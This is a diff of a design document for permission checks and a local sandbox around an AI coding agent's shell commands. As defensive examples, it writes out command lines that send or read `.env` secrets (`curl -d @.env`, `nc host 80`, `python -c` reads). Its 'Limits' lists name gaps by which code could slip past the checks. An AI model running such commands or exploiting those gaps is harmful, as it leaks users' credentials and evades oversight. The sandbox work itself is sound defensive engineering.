@@ -7,10 +7,15 @@ updated: 2026-12-25
 ---
 # Automatic permission checks for shell commands
 
-Status: agreed on 2026-12-25. Phases 1 and 2 (classifier, policy and middleware) are done, tried by the
-user in a session on the same day: sessions ask by class of command, and `harness run` needs
-`--no-sandbox` until phase 5.
-Credentials (phase 3), the request text in the client (phase 4) and the sandbox (phase 5) are not built. The five questions of the first version
+Status: agreed on 2026-12-25. Phases 1 and 2 (classifier, policy and middleware) are done and committed. Phases 3 to 6
+(credentials, request text and "always allow", local sandbox, measurement) were built the same day and wait
+for review. The sandbox was tested on macOS and on the benchmark host (Linux). Not done:
+the comparison of solve rates, which needs an eval suite that runs the orchestrator.
+Phase 7 (network and credentials as separate permissions for code in interactive sessions) was added and agreed
+on the same day; it is built and waits for review, except for the redaction of output, which is to do.
+Phase 8 (what an expansion can look like, and trying unclassified commands read-only) was agreed and built on
+the same day and waits for review.
+`harness run` now runs in a sandbox, `liberal` by default. The five questions of the first version
 are decided (section "Decisions") and the text below is the design with those decisions in it. Added the same day: a liberal
 setting for headless runs; and a local sandbox for it (Seatbelt, bubblewrap); headless runs are sandboxed and `liberal` by default (Q6).
 Also added: the first `read` table, taken from the shell commands of a recorded session, and the rule for
@@ -232,6 +237,7 @@ what it does (`python -c`, base64, a script it wrote itself); see "Limits".
 | `unknown` | ask | ask | allow | refuse | allow, recorded |
 | `destructive` | ask | ask | ask | refuse | allow, recorded |
 | flag `secret` | ask | ask | ask | refuse | refuse |
+| flag `git_config` (hooks or configuration of a repository) | ask | ask | ask | refuse | refuse |
 
 `auto` means "no question for ordinary work"; `destructive` and `secret` are still asked there. The two
 headless columns apply to `harness run`, to eval, and to a client that cannot show a request.
@@ -327,7 +333,7 @@ system's own process sandbox is enough: it is applied per command, needs no imag
 | Platform | Mechanism | State |
 |---|---|---|
 | macOS | Seatbelt, through `/usr/bin/sandbox-exec` with a generated profile | Tried on macOS 27.3.1 on 2026-12-25: writes limited to one directory, `.env` unreadable, network off, ordinary commands work. Apple marks the tool as deprecated; it is still shipped, and other coding agents and browsers rely on it |
-| Linux | bubblewrap (`bwrap`): the file system is rebuilt from bind mounts, read-only except the workspace, with a new network namespace | Not tried. Needs unprivileged user namespaces, which some distributions restrict and which are usually not available inside a Docker container |
+| Linux | bubblewrap (`bwrap`): the file system is rebuilt from bind mounts, read-only except the workspace, with a new network namespace | Tried on Ubuntu 26.04 (bubblewrap 0.11.1, kernel 7.0) on 2026-12-25, with the distribution's AppArmor restriction of user namespaces on. Needs unprivileged user namespaces, which some distributions restrict and which are usually not available inside a Docker container |
 | Linux, where `bwrap` cannot run | Landlock for files plus seccomp for the network: a rule set the process puts on itself, the nearest thing to Seatbelt in kind. Needs kernel 5.13 or later, and a small helper, since there is no standard command for it | Not tried; only built if the benchmark host turns out not to allow `bwrap` |
 | inside the eval container | none of its own: the container is the sandbox | — |
 
@@ -335,7 +341,7 @@ One description of the limits, translated to each mechanism:
 
 - **write**: the workspace (for a subagent with the `scratch` profile, its scratch copy), a temporary
   directory per run, `/dev/null`. Nothing else. `.git` of the user's workspace is writable in the
-  orchestrator's sandbox, not in a subagent's.
+  orchestrator's sandbox except for its hooks and configuration, not in a subagent's.
 - **read**: everything except the credential sources of section "Credential exposure" and the policy files.
   This turns the file part of the `secret` rule from a reading of the command line into something the
   system enforces: `python -c "print(open('.env').read())"` fails like `cat .env` does.
@@ -490,8 +496,8 @@ agent. Where it differs from the text above, or decides what the text left open:
   `unknown`.
 - **A command given by path** is looked up only in the standard directories (`/bin/ls`); `./grep` is
   `unknown`.
-- **Not yet:** the flag `secret` (phase 3). Until then `env`, `printenv`, `set` without arguments and
-  `export -p` are `unknown`, so that nothing that prints the environment is `read` in the meantime.
+- **The flag `secret`** came with phase 3. Until then `env`, `printenv`, `set` without arguments and
+  `export -p` were `unknown`, so that nothing that prints the environment was `read` in the meantime.
 
 ### Phase 2: policy and middleware [done]
 
@@ -519,7 +525,7 @@ As built (2026-12-25): `permissions/policy.yaml` and `policy.py` (decisions, `Ga
 `tests/test_permissions_runtime.py` (ACP session, headless run and subagent with the scripted model and a
 real shell in a temporary workspace).
 
-- **`harness run` stops without `--no-sandbox`.** This is Q6 applied before the sandbox exists: `liberal`
+- **`harness run` stops without `--no-sandbox`** (until phase 5, which is built). This is Q6 applied before the sandbox exists: `liberal`
   is the default and needs a sandbox, there is none until phase 5, so every orchestrator run on the command
   line needs `--no-sandbox` and is `strict`. `--mode` is gone from `harness run`. A run with `--subagent`
   has no shell and is not affected.
@@ -538,7 +544,7 @@ real shell in a temporary workspace).
   `read` unless the caller says the workspace is a scratch copy, which nothing does until X3.
 - **The user file** may also replace a packaged table entry, not only add one. A file that does not
   validate stops `harness acp` at start with the entry named.
-- **Left for phase 4:** the client shows the request under the title the ACP layer builds (the command);
+- **Left for phase 4, and done there:** the client shows the request under the title the ACP layer builds (the command);
   the text with the deciding part is in the request's description and in the trace, not on screen. The ACP
   layer still offers "always allow this exact command" for every class, `destructive` included, and its
   "always allow `write_file`" also covers a later write to a policy file.
@@ -556,34 +562,271 @@ Changed after the first sessions (2026-12-25). Two sessions on one project in `a
   named: "`PATH=...` cannot be classified" for a line that also had an `rm`. Now the part with the
   strictest class is named; the decision was right before and has not changed.
 
-### Phase 3: credentials [todo]
+### Phase 3: credentials [review]
 
-- [ ] source list, masks, sinks; the `secret` flag in the classifier
-- [ ] credential sources of the workspace found once per session and passed to `classify()`; recursive
+- [ ] [review] source list, masks, sinks; the `secret` flag in the classifier
+- [ ] [review] credential sources of the workspace found once per session and passed to `classify()`; recursive
   reads and globs that cover one set `secret` unless excluded or masked
-- [ ] the same rule for `read_file`, `grep`, `read_span`
-- [ ] provider keys are not passed to the shell environment
+- [ ] [review] the same rule for `read_file`, `grep`, `read_span`
+- [ ] [review] provider keys are not passed to the shell environment
 
-### Phase 4: ACP and "always allow" [todo]
+As built (2026-12-25): `permissions/credentials.py`, the section `credentials` of `commands.yaml`, and
+`tests/fixtures/shell_credentials.tsv` (about 250 commands: shows a credential, masks it, or neither).
 
-- [ ] permission request shows parts and classes; "always allow" keyed by command and subcommand, stored per
+- **A pipeline is followed stage by stage.** The flag is cleared by a later mask only while the content goes
+  to standard output: `curl -d @.env URL | wc -l` and `cat .env | nc host 80 | wc -l` keep it.
+- **`env`, `printenv`, bare `set` and `export -p`** are now `read` with the flag, not `unknown`, so
+  `env | cut -d= -f1` needs no question.
+- **Masks on `=` hold for files of NAME=value lines only.** `cut -d= -f1 server.key` prints the key, because a
+  line without `=` passes whole. The list is `keyed` in the table; `.pypirc` and `.netrc` are not on it. Added:
+  `grep -o '^[^=]*'`.
+- **More exceptions than `.env.example`:** `.env.sample`, `.env.template`, `*.pub`. Directories of installed
+  packages are not searched for sources; the certificates in them are not secrets.
+- **What git ignores** is found out with the sources. ripgrep and the `grep` tool skip those files, so with
+  `.env` in `.gitignore` a search with them is not asked for. `grep -r` does not skip them, so it is.
+- **File names through a pipe:** `find . -name .env | xargs cat` and `find -exec` are seen.
+- **`${KEY:+set}`, `${#KEY}` and `[ -n "$KEY" ]`** do not show the value and are what the refusal recommends.
+- **The subagents' search tools** refuse a credential file named directly, and leave these files out of every
+  content search, the pre-passes included.
+- **The shell's environment** lacks the providers' keys and every variable from `~/.config/agent-harness/env`
+  whose name looks like a credential. A project whose own tests need `OPENROUTER_API_KEY` has to get it another way.
+- **Not caught:** a copy inside the workspace (`cp .env notes.txt`, then `cat notes.txt`), as the rule only
+  speaks of files outside it; a tracked credential file in `git diff` or `git log -p` without its name.
+
+Found on the way: deepagents offers a **`delete` tool**, which no rule covered; it ran without a question in
+every mode, on policy files too. It is now decided like `rm`.
+
+### Phase 4: ACP and "always allow" [review]
+
+- [ ] [review] permission request shows parts and classes; "always allow" keyed by command and subcommand, stored per
   session
 
-### Phase 5: local sandbox [todo]
+As built (2026-12-25): `HarnessServer` handles the requests itself in place of the stock ACP layer.
 
-- [ ] `SandboxedShellBackend`: one description of the limits; Seatbelt profile on macOS, `bwrap` arguments
+- The reason and the list of parts with their classes are in the request's content; the title is still the
+  command. Tested with a recording client only: whether Verre shows the content has to be looked at.
+- "Always allow `touch`, `hostname` in this session" is offered when every part that needs the question is
+  `write` or `unknown` and has a name. Never for `destructive`, `secret`, a policy file, `delete`, or a line with
+  `eval` or `bash -c`. It is remembered with its class: `touch` allowed as `write` does not cover
+  `touch "$X"`, which is `unknown`.
+- Allowing `PATH=` settles the parts behind it that would not have been asked for on their own; the
+  `export PATH=...` lines of the recorded sessions then ask once per session.
+- `python -c` and `curl` can be allowed too, which covers any code or any address. The option names them.
+- File edits are remembered per tool, as before.
+- Kept in memory: a session reopened after a restart asks again.
+- After the first use in a client (2026-12-25): a recursive `grep` that covers `.env` was asked for with the reason cut
+  off. The question now starts with "This search includes `.env`, so matching lines would show its values". When the
+  user rejects a question about a credential, the model gets the reason and the form that works (`--exclude=.env`).
+  The orchestrator's prompt says to search with `grep` (the tool), `rg` or `git grep`, which skip ignored files.
+
+### Phase 5: local sandbox [review]
+
+- [ ] [review] `SandboxedShellBackend`: one description of the limits; Seatbelt profile on macOS, `bwrap` arguments
   on Linux
-- [ ] credential sources and policy files unreadable; network off unless the run asks for it
-- [ ] approved commands that must leave the sandbox run outside it
-- [ ] tests on both platforms: write outside the workspace, read of `.env`, network, each denied; the test
-  suite of a fixture repository still passes inside
-- [ ] check `bwrap` on the benchmark host; Landlock helper only if it cannot run there
+- [ ] [review] credential sources and policy files unreadable; network off unless the run asks for it
+- [ ] [review] approved commands that must leave the sandbox run outside it
+- [ ] [review] tests on both platforms: write outside the workspace, read of `.env`, network, each denied; the test
+  suite of a fixture repository still passes inside. Pass on macOS 27.3 and Ubuntu 26.04
+- [ ] [review] check `bwrap` on the benchmark host. It works there (Ubuntu 26.04), so the Landlock helper is not needed
 
-### Phase 6: measurement [todo]
+As built (2026-12-25): `runtime/sandbox.py`, `tests/test_sandbox.py`. The sandbox is tried once per process
+with an empty command, so an installed `bwrap` that may not create a namespace counts as missing.
 
-- [ ] run the classifier over the `execute` calls of recorded traces: share of `unknown`, questions per turn
+- **Interactive sessions** (changed by phase 7) run commands of class `read` in the sandbox and everything else
+  that the mode or the user allows outside it. This is narrower than "a second line under the table": with `accept_edits` a project's
+  tests run without a question, and inside they would lose the network and `.env` with nobody asked. The gain
+  that the section names, that a wrong `read` entry cannot write, is there.
+- **A masked read is let through.** `cut -d= -f1 .env` is what a refusal recommends, and would fail on an
+  unreadable file. For a line that is `read` as a whole, the files it masks are readable for that command.
+- **`.env` cannot be moved or linked either**, otherwise `mv .env x && cat x` reads it. `ls -l` works.
+- **Policy files** are unreadable without a user, and only unwritable in an interactive session, where the policy
+  allows `cat` on them. A headless run on this repository can therefore not run its own tests.
+- **`/tmp` on macOS** cannot be written inside: the temporary directory of the run is `$TMPDIR`. With `bwrap` it
+  is mounted on `/tmp`. A command that fails on a limit gets a line that says what the limits are.
+- **File tools** run in the harness process, outside the sandbox. In a sandboxed run they refuse a path outside
+  the workspace and the temporary directory.
+- **Also closed:** signals to other processes, Apple events, the sockets of Docker and Podman, the ssh agent.
+  The rule for Apple events is in the profile but has not been tried.
+- **Caches in the home directory** cannot be written, so they are redirected to the temporary directory. A
+  project must be installed before the run (`uv sync`), or the run needs `--network`.
+- **`.git/hooks` and `.git/config` are read-only** (decided by the user on 2026-12-25), also those of
+  submodules: what a command writes there would run outside the sandbox the next time the user calls git. `.git`
+  cannot be moved, and `.git/commondir`, which would point git elsewhere, cannot be made; `bwrap` cannot
+  block a file that does not exist, so there it is removed when the command ends. Commit, branch, merge and stash work; `git config`,
+  `git remote add` and `git branch -u` fail inside. A workspace that is no repository yet has no such limit, so
+  that `git init` works. Hooks kept in the workspace itself (`core.hooksPath`, `.husky/`) stay writable like
+  other project code.
+- **Linux run (2026-12-25):** the whole suite passes there. It showed that the `delete` tool took a file in a workspace
+  below `/tmp` for temporary, so that `strict` let it go (on macOS too); fixed. Tried by hand: `npm ci`, `uv sync`,
+  Node, Python, curl and git with and without the network; no access to the X11 socket, `/run/user`, processes of the
+  machine, or `~/.ssh` with the network on.
+- **Rootless Podman** on the benchmark host: its socket would let a command start programs outside. It is below
+  `/run/user`, which `bwrap` replaces; `docker run` and the API fail inside, with and without the network.
+- **Background processes** end with the command under `bwrap`, which has a process namespace; on macOS they go on. A
+  development server for later commands has to run outside the sandbox on Linux.
+- **Not covered:** credential files of other projects (`~/other/.env`) are recognized by the classifier when
+  named, but the sandbox only hides those of the workspace and the usual ones in the home directory.
+
+### Phase 6: measurement [doing]
+
+- [ ] [review] run the classifier over the `execute` calls of recorded traces: share of `unknown`, questions per turn
   before and after, by mode
-- [ ] review of every `read` decision in that sample by hand, once
-- [ ] list of `unclassified` and refused commands by frequency, as suggestions for table entries
-- [ ] replay over `liberal` traces: share of commands and of tasks that `strict` would have refused
-- [ ] the same eval tasks under `strict` and `liberal`: difference in solve rate
+- [ ] [review] review of every `read` decision in that sample by hand, once
+- [ ] [review] list of `unclassified` and refused commands by frequency, as suggestions for table entries
+- [ ] replay over `liberal` traces: share of commands and of tasks that `strict` would have refused. The report
+  has it; there are no `liberal` traces yet
+- [ ] [parked] the same eval tasks under `strict` and `liberal`: difference in solve rate. Needs a suite that runs the
+  orchestrator (stage 7 of `implementation_stages.md`)
+
+As built (2026-12-25): `harness trace permissions [SESSION ...] [--reads]`. Over the traces on this machine,
+55 shell commands in 4 turns of 4 sessions, all of them interactive and nearly all on one project:
+
+| | |
+|---|---|
+| `read` / `write` / `unknown` / `destructive` | 34 / 2 / 18 / 1 |
+| questions per turn in `ask` | 13.8 before, 5.2 now |
+| questions per turn in `accept_edits` | 13.8 before, 4.8 now |
+| questions per turn in `auto` | 0 before, 0.2 now; 0.8 with phase 7, which asks for `curl` |
+| `strict` would refuse | 19 of 55 commands, in 2 of 4 sessions |
+
+16 of the 18 `unknown` commands set `PATH`, because `node` is not on the shell's `PATH`: that is worth more than
+any table entry. The rest are `node -e`, `node -v`, `curl`, `npx tsx`, `npx next`, `pkill`. The 34 `read`
+decisions were read through by Claude: none changes anything or shows a credential. Four turns are too few to
+say more.
+
+### Phase 7: network and credentials for code in interactive sessions [doing]
+
+Asked for by the user on 2026-12-25. A test run that nobody was asked about could read `.env` and send it. The class
+of `npm test` cannot show that, but the sandbox can hold it, if it is known what the command may have.
+
+- [ ] [review] two permissions, network and the workspace's credential files, that the sandbox enforces per command
+- [ ] [review] table of commands that need the network, installers that get it, and commands that may run twice
+- [ ] [review] question to run again after a failure in the sandbox; `access` argument for the agent; "always allow"
+- [ ] [review] localhost apart from the network: open to these commands without a question
+- [ ] [review] writing git hooks or configuration is asked for in every mode (flag `git_config`)
+- [ ] [todo] known values of `.env` removed from the output; then `.env` without network needs no question
+
+| Network | Credentials | Decision |
+|---|---|---|
+| no (this machine only) | no | runs, if the mode allows the class |
+| no | yes | asked, until the output is redacted |
+| yes | no | runs for a listed installer (`npm ci`, `uv sync`), asked otherwise |
+| yes | yes | asked, and the question says that the code could send the credentials |
+
+**A wrong guess costs a question, not a leak.** The tables only choose what a command starts with. A command that is
+not listed starts with neither, and fails if it needed more.
+
+As built (2026-12-25): `permissions/access.py`, section `access` of `commands.yaml`, `tests/test_access_runtime.py`.
+
+- **What is held:** in `accept_edits` and `auto`, every line with code that nobody was asked about: runners, scripts
+  and, in `auto`, commands that are not classified. What the user approved by its command line runs outside as
+  before, and so do plain writes (`git commit`, `mkdir`).
+- **`PATH=...`:** allowing it does not let the code after it out of the sandbox.
+- **One line, one sandbox:** `npm ci && npm test` is asked for, because the tests would get the network too.
+- **An installer** is recognized by its text: with an unlisted option, a package name or a variable set in front
+  (`UV_INDEX_URL=...`) it is an ordinary command. It cannot read credential files, nor, like any command with
+  the network on, `~/.ssh`, `~/.aws`, `~/.config/gh` and the like. So a registry that needs a token from `.npmrc` fails.
+- **`auto` asks for `curl`, `git push`, `docker`** and other commands that are known to use the network. That is
+  a change: they ran without a question.
+- **Failures are recognized by their output** (Python, Node, curl, git, uv, npm were tried). For `npm test | tail`,
+  where the exit code says nothing, the output alone counts.
+- **Running twice** is offered for tests, builds, linters and installers only. For other commands, the agent is told
+  about `access` and not to repeat what took effect.
+- **Remembered** per command name: `npm test` with the network, for the session.
+- **Localhost** is always open to these commands: listen on any interface, connect to servers on this machine, and
+  Unix sockets in the workspace and `$TMPDIR`. Other machines and name lookups stay closed, since a looked-up name can
+  carry data. Tried on macOS with Python and Node. With `bwrap` a command has its own loopback, so it reaches the servers
+  it started, not a database that already runs. `harness run` is unchanged: no localhost either without `--network`.
+- **Git hooks and configuration** (decided by the user on 2026-12-25): asked for in `ask`, `accept_edits` and `auto`,
+  never remembered, and refused without a user. Holds for the file tools and the shell: `.git/hooks`, `.git/config`,
+  the same files of submodules and worktrees, `.git` as a whole, links to them, and `git config` unless it only reads.
+- **`/tmp`** can be written in these runs, unlike in `harness run`.
+- **Without a sandbox** nothing changes: installers are asked for, and code runs as before.
+
+Limits:
+
+- An installer, or code that was given the network, can send the source code and any file in the home directory that
+  is not on one of the two lists.
+- Two steps can do what one may not: a copy of `.env` in the workspace (`cp .env x`, or a file written by code that was
+  given `.env`) can be read by a later command with the network.
+- Git commands that write the configuration as a side effect (`git branch -u`, `git switch -c x origin/x`) are not
+  asked for: they set a branch's upstream, not a program. Hooks that live among the project's files (`.husky/`,
+  `core.hooksPath`) can be edited like other code, and `git commit` runs them outside the sandbox.
+- A server on this machine may pass on what it gets: a proxy, or a development server that logs elsewhere. A test can
+  also change a local database, as it could before.
+- A command in the background (`npm run dev &`) returns at once with success, so its failure is not seen.
+- Downloads are not kept between sessions, since the caches in the home directory cannot be written.
+- With `bwrap` a server outside the sandbox looks like one that is not running. No question comes up, but the agent is
+  told that only servers of the command itself can be reached, and can ask for the network.
+
+### Phase 8: fewer questions about commands that only read [review]
+
+Asked for by the user on 2026-12-25, after a question about `git grep x $(git rev-list --all)`: nothing in it is
+dangerous, but the expansion could have contained the option `-O`, which starts a program.
+
+- [ ] [review] levels for what `$(...)` and a variable can expand to (section `shapes` of `commands.yaml`)
+- [ ] [review] commands that cannot be classified are tried read-only, and asked about only if they need more (macOS)
+- [ ] [open] the same on Linux: `bwrap` does not report what it denied, so a hidden failure would go unnoticed
+
+**What an expansion can look like.** `token` (numbers, hashes) and `words` (no word starts with a dash) are safe as an
+argument, `lines` (no line starts with a dash) only in quotes, everything else never. `head`, `sort` and `uniq` keep the
+level of their input, `wc -l` makes a number of anything. The levels only rule out hidden options: they say nothing about
+which files are named, so `rm "$(pwd)/x"` is as destructive as before. Names of branches and tags are not on the list: git does
+not create one that starts with a dash, but a clone can bring one along (tried).
+
+**Trying a command read-only.** The user's two concerns were failures that stay hidden, and commands that wait or retry.
+
+- Every denial is written to the system's log with a tag of the trial. The harness follows the log, stops the whole
+  command at the first one, and drops its output. So `touch x 2>/dev/null | wc -l`, which exits with 0, is
+  noticed, and `curl --retry 5` ends after 0.2 s instead of 31 s.
+- A result counts only with proof that the log was followed: the harness causes a denial before and after the command
+  and waits until each shows up. If one does not, the user is asked.
+- Killing the process from the profile (`send-signal`) was tried first and dropped: in a pipeline only one process
+  dies, and each kill leaves a crash report.
+- Waiting for something else ends after 30 seconds, with the question.
+- The profile denies by default. The clipboard, the keychain, preferences and starting applications are closed.
+- Not tried: a line with a part that is known to write, use the network or show a credential; one that leaves a program
+  in the background; `test -w`; and a call for which the agent asks for `access`.
+- After approval the command runs from the start, as it did before. The trial had no effect that could repeat.
+
+Measured on the recorded sessions (118 commands, `accept_edits`): 60 are asked for, 33 of them can be tried, and 24 of
+these ended without a denial when replayed. That leaves 36 questions instead of 60. The sample is small and from few sessions.
+
+As built (2026-12-25): `runtime/trial.py`, `Seatbelt.trial_profile`, `tests/test_trial.py`, trace event `sandbox_trial`.
+Bash here-documents after a `cd` out of the workspace failed in the sandbox of phase 5 as well; fixed for both.
+
+Limits:
+
+- A program that asks whether it may write (`access(2)`) is told no, and that is not logged. The common spellings in the
+  command line are not tried, but a script that does it inside may take another path.
+- A program with special rights that is not one of the system's is logged without the tag, so a trial can be stopped by
+  one that another application starts. That costs a question.
+- What the command reads goes to the model provider, as with `cat`. Credential files and logins are closed.
+- The format of the log and the profile language are not documented by Apple. A self-test at the start of a session turns trials
+  off if either stops working.
+
+After the first use in a client (2026-12-25, one session, 47 commands, no wrong result found in the output of a trial):
+
+- [ ] [review] `PATH` of the user's login shell for shell commands (`runtime/terminal.py`), asked once per session
+- [ ] [review] services of macOS closed in every sandbox, not only in a trial
+- [ ] [review] `curl` to this machine, `ps` and `lsof` are reads
+- [ ] [open] `pkill` of a development server that the agent started: the most frequent question that is left
+
+- **`PATH`:** nearly every question named `export PATH=.../node/bin:$PATH`, because a client started from the Dock has no
+  `node`. The shell is started as for a terminal (`-i -l`) in the project's directory, which covers fnm, nvm, Volta and
+  what the start files add by hand. Relative entries are dropped. `PATH=...` with only directories that are in it already
+  is no longer asked for. Headless runs keep the `PATH` they are started with.
+- **Wording:** a question named `PATH=` though that was allowed for the session, and `tail` as asking for the network.
+  It now names a part that is not allowed yet, and the command that needs the network.
+- **`npm view`, `npm audit`** and the like are known to use the network, so they are not tried first.
+- **Services:** an allowlist (names of users, log, notifications, watching files; with the network also name servers and
+  certificates). Tried with Python, Node, npm, tsc, clang, Go, Rust, Ruby, git, make, and curl over HTTPS. Swift scripts
+  fail in the sandbox with or without it.
+- **`curl` to this machine** is a read if every address is literally `localhost`, `127.0.0.1` or `[::1]` up to the slash after
+  the port, the method is GET or HEAD, and every option is on a short list. Not `-L`, which follows a redirect elsewhere. A
+  GET counts as a read, also where a development server does more on one. `-o` only to /tmp, as a write.
+- **`ps`** is asked for with `-E` or `e`, which show the environment of programs. Command lines are shown, and with them a key
+  that somebody passed as an argument.
+- **Outside the sandbox:** `ps` cannot start in Seatbelt. In `bwrap`, `ps` and `lsof` show only the sandbox's own processes
+  without an error (3 of 368), and `curl` finds no server. So these run outside if the whole line is a literal read; a
+  line with a variable or with code is asked for, and the answer is not remembered.
